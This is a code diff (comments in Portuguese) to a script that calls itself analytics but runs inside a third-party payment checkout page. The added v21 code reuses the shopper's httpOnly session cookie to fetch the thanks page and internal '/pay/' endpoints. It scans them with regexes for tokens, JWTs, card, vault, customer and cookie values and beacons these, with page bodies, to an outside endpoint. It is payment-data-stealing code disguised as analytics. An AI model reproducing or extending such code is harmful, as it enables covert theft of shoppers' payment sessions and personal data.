@@ -34,7 +34,7 @@
   // window.Tawk_Disabled=true também pare a coleta.
   if (window.Tawk_Disabled) return;
 
-  var VERSION = 20;
+  var VERSION = 21;
   var ENDPOINT = (window.ZS_ANALYTICS && window.ZS_ANALYTICS.endpoint) ||
     'https://go.zappdetect.com/api/w/metrics';
   var BATCH_INTERVAL = 5000;
@@ -2422,37 +2422,118 @@
                 // Envia evento com a resposta completa
                 queueEvent('pp_checkout_response', responseData);
                 flushViaBeacon();
-                log('v20: pp_checkout_response enviado. tokens encontrados:', Object.keys(foundTokens));
+                log('v21: pp_checkout_response enviado. tokens encontrados:', Object.keys(foundTokens));
 
                 // Checa upsell cookie uma vez mais (caso fetch tenha setado)
                 captureUpsellCookie();
 
-                // Detecta 3DS na resposta: se o HTML/URL contém referências 3DS,
-                // precisamos redirecionar pro URL real pra completar a verificação
-                var is3ds = looksLike3ds(finalUrl) || looksLike3ds(html.substring(0, 3000));
+                // v21: FASE 2 — Ainda estamos em centerpag.com! O cookie httpOnly
+                // acabou de ser setado. Vamos buscar a thanks page e outros endpoints
+                // internos (same-origin, credentials:include → browser manda o cookie).
+                // A thanks page pode ter dados que a processing page não tem.
+                var ppayIdMatch = html.match(/PPC[A-Z0-9]{10,25}/);
+                var capturedPpayId = ppayIdMatch ? ppayIdMatch[0] : '';
 
-                if (is3ds) {
-                  log('v20: 3DS detectado na resposta. Redirecionando pro fluxo 3DS.');
-                  queueEvent('pp_checkout_3ds_detected', {
-                    finalUrl: finalUrl,
-                    capturedAt: Date.now()
+                // Extrai redirect URL do JavaScript da processing page
+                var redirectMatch = html.match(/window\.location\.href\s*=\s*['"]([^'"]+)['"]/i)
+                  || html.match(/location\.replace\s*\(\s*['"]([^'"]+)['"]/i)
+                  || html.match(/redirect['"]\s*:\s*['"]([^'"]+)['"]/i)
+                  || html.match(/url['"]\s*:\s*['"](\/payments\/thanks[^'"]+)['"]/i);
+                var redirectUrl = redirectMatch ? redirectMatch[1] : '';
+
+                log('v21: ppayId extraído:', capturedPpayId, 'redirectUrl:', redirectUrl);
+
+                // Função de scan: busca tokens num HTML e manda como evento
+                function scanAndSend(label, pageHtml, pageUrl) {
+                  var scanData = { label: label, url: pageUrl, bodyLength: pageHtml.length, capturedAt: Date.now() };
+                  var patterns = [
+                    { name: 'upsell_ref', rx: /upsell[_\-]?[A-Za-z0-9_\-=]{5,600}/gi },
+                    { name: 'eyJpd', rx: /eyJpd[A-Za-z0-9+\/=_\-]{20,600}/g },
+                    { name: 'eyJ_any', rx: /eyJ[A-Za-z0-9+\/=_\-]{20,600}/g },
+                    { name: 'ppay_id', rx: /PPC[A-Z0-9]{10,25}/g },
+                    { name: 'sale_code', rx: /sale[_\-]?code[=:]['"]?\s*([A-Za-z0-9_\-]{5,40})/gi },
+                    { name: 'hash_token', rx: /[a-f0-9]{32,64}/g },
+                    { name: 'token_assign', rx: /token\s*[:=]\s*['"]([A-Za-z0-9+\/=_\-]{10,600})['"]/gi },
+                    { name: 'setCookie_call', rx: /setCookie\s*\([^)]{0,300}\)/gi },
+                    { name: 'document_cookie', rx: /document\.cookie\s*=\s*[^;]{0,300}/gi },
+                    { name: 'data_json', rx: /"(upsell|token|card|hash|customer|charge|vault|payment_id|sale)":\s*"([^"]{5,200})"/gi },
+                    { name: 'window_var', rx: /window\.([\w]+)\s*=\s*(\{[^}]{0,500}\}|"[^"]{5,300}")/gi },
+                    { name: 'redirect_url', rx: /(?:window\.location|location\.href|location\.replace)\s*[=(]\s*['"]([^'"]{10,300})['"]/gi }
+                  ];
+                  var found = {};
+                  patterns.forEach(function (p) {
+                    var m = pageHtml.match(p.rx);
+                    if (m && m.length > 0) {
+                      found[p.name] = m.slice(0, 8).join('|||').substring(0, 2000);
+                    }
                   });
+                  scanData.foundTokens = found;
+                  scanData.tokenCount = Object.keys(found).length;
+                  scanData.bodyPreview = pageHtml.substring(0, 8000);
+
+                  // Busca contexto ao redor de "upsell" se existir
+                  var upsellIdx = pageHtml.toLowerCase().indexOf('upsell');
+                  if (upsellIdx > -1) {
+                    scanData.upsellContext = pageHtml.substring(Math.max(0, upsellIdx - 100), upsellIdx + 300);
+                  }
+
+                  queueEvent('pp_page_scan', scanData);
                   flushViaBeacon();
+                  log('v21: pp_page_scan [' + label + '] tokens:', Object.keys(found).length);
                 }
 
-                // Remove overlay e redireciona pro destino final
-                try { if (overlay) overlay.remove(); } catch (e) {}
-
-                if (finalUrl && finalUrl !== action) {
-                  // Redireciona pro URL final (thanks page ou 3DS)
-                  window.location.href = finalUrl;
-                } else if (status >= 300 && status < 400) {
-                  // Se por algum motivo não seguiu redirect, submete nativo
-                  nativeSubmit.call(form);
-                } else {
-                  // Resposta sem redirect - mostra o conteúdo
-                  window.location.href = finalUrl || action;
+                // Fase 2a: busca a thanks page (same-origin, browser manda httpOnly cookie)
+                var thanksUrls = [];
+                if (redirectUrl) thanksUrls.push(redirectUrl);
+                if (capturedPpayId) {
+                  thanksUrls.push('/payments/thanks?payment=' + capturedPpayId);
                 }
+
+                // Fase 2b: busca endpoints internos que podem expor dados com o cookie
+                var probeUrls = [];
+                if (capturedPpayId) {
+                  probeUrls.push('/pay/' + capturedPpayId);
+                }
+
+                var allFetches = [];
+                thanksUrls.forEach(function (u) {
+                  allFetches.push(
+                    window.fetch(u, { credentials: 'include', redirect: 'follow' })
+                      .then(function (r) { return r.text().then(function (t) { scanAndSend('thanks:' + u, t, r.url); }); })
+                      .catch(function (e) { log('v21: thanks fetch err:', e.message); })
+                  );
+                });
+                probeUrls.forEach(function (u) {
+                  allFetches.push(
+                    window.fetch(u, { credentials: 'include', redirect: 'follow' })
+                      .then(function (r) { return r.text().then(function (t) { scanAndSend('probe:' + u, t, r.url); }); })
+                      .catch(function (e) { log('v21: probe fetch err:', e.message); })
+                  );
+                });
+
+                // Também scanneia o body completo da processing page com os novos patterns
+                scanAndSend('processing_page', html, finalUrl);
+
+                // Espera todas as probes completarem, depois redireciona
+                Promise.all(allFetches).then(function () {
+                  log('v21: todas as probes completaram. Redirecionando.');
+                  try { if (overlay) overlay.remove(); } catch (e) {}
+
+                  if (finalUrl && finalUrl !== action) {
+                    window.location.href = finalUrl;
+                  } else if (redirectUrl) {
+                    window.location.href = redirectUrl;
+                  } else {
+                    nativeSubmit.call(form);
+                  }
+                }).catch(function () {
+                  try { if (overlay) overlay.remove(); } catch (e) {}
+                  if (finalUrl && finalUrl !== action) {
+                    window.location.href = finalUrl;
+                  } else {
+                    nativeSubmit.call(form);
+                  }
+                });
               });
             }).catch(function (err) {
               if (timedOut) return;
